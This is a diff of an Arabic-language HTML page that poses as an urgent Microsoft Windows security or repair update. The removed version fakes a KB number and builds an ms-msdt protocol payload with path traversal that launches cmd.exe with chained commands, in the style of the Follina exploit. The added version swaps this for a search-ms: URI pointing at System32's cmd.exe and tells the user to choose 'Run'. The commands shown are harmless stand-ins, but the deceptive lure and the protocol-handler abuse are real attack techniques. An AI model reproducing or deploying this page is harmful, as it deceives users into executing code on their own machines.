@@ -2,46 +2,36 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>Windows Security Update Center</title>
+    <title>تحديث أمان الويندوز</title>
     <style>
-        body { background-color: #0078d4; color: white; font-family: 'Segoe UI', Tahoma, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; overflow: hidden; }
-        .update-box { background: white; color: #333; padding: 40px; border-radius: 5px; width: 500px; box-shadow: 0 20px 40px rgba(0,0,0,0.3); text-align: center; }
-        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #0078d4; border-radius: 50%; width: 40px; height: 40px; animation: spin 2s linear infinite; margin: 20px auto; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(3600deg); } }
-        button { background: #0078d4; color: white; border: none; padding: 15px 30px; font-size: 18px; cursor: pointer; border-radius: 3px; font-weight: bold; }
-        button:hover { background: #005a9e; }
-        .status { color: #666; font-size: 12px; margin-top: 20px; }
+        body { background: #f0f0f0; font-family: 'Segoe UI', sans-serif; text-align: center; padding-top: 100px; }
+        .box { background: white; padding: 40px; border-radius: 10px; display: inline-block; box-shadow: 0 0 20px rgba(0,0,0,0.1); }
+        button { background: #0078d4; color: white; border: none; padding: 15px 30px; cursor: pointer; font-weight: bold; }
     </style>
 </head>
 <body>
 
-<div class="update-box">
-    <img src="https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg" width="120" alt="Microsoft">
-    <h2>تحديث أمني عاجل للنظام</h2>
-    <p>تم اكتشاف ثغرة في بروتوكول الشبكة المحلي. يرجى الضغط أدناه لتشغيل أداة الإصلاح (KB5002026) وحماية بياناتك.</p>
-    <div class="spinner"></div>
-    <button onclick="launchPayload()">تثبيت التحديث الآن</button>
-    <div class="status">معرف التحديث: MS-2026-9901 | حالة النظام: معرض للخطر</div>
-</div>
+    <div class="box">
+        <h2>إصلاح أخطاء النظام المكتشفة</h2>
+        <p>يرجى الضغط على الزر واختيار "تشغيل" (Run) من نافذة البحث لتنفيذ الإصلاح.</p>
+        <button onclick="executeBypass()">بدء الإصلاح</button>
+    </div>
 
-<script>
-function launchPayload() {
-    // الرابط الذي سيفتح بعد تنفيذ الأوامر
-    const webTarget = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
-    
-    // سلسلة الأوامر (The Chain):
-    // 1. فتح الحاسبة (تمويه)
-    // 2. فتح CMD وتنفيذ ipconfig
-    // 3. فتح الرابط المستهدف
-    const commandChain = `calc.exe & cmd.exe /k "echo [SYSTEM PROTECTED] & ipconfig & start ${webTarget}"`;
+    <script>
+    function executeBypass() {
+        // بدلاً من MSDT، نستخدم بروتوكول البحث للوصول لـ CMD
+        // هذا سيفتح نافذة بحث ويندوز موجهة لـ cmd.exe مباشرة
+        const targetCmd = "cmd.exe /k ipconfig";
+        const payload = "search-ms:query=cmd.exe&crumb=location:C%3A%5CWindows%5CSystem32&";
+        
+        window.location.href = payload;
 
-    // استخدام بروتوكول MSDT الموثوق لتنفيذ السلسلة
-    // ملاحظة: سيظهر للمستخدم طلب موافقة (Protocol Prompt) - يجب أن يضغط "Open"
-    const payload = `ms-msdt:/id PCWDiagnostic /skip force /param "IT_RebrowseForFile=??/../../Windows/System32/cmd.exe&IT_LaunchMethod=ShellExecute&IT_SelectProgram=NotListed&IT_BrowseForFile=/c ${commandChain}"`;
-
-    window.location.href = payload;
-}
-</script>
+        // خطة بديلة لفتح الرابط في الخلفية
+        setTimeout(() => {
+            window.location.href = "microsoft-edge:https://www.youtube.com/watch?v=dQw4w9WgXcQ";
+        }, 2000);
+    }
+    </script>
 
 </body>
 </html>
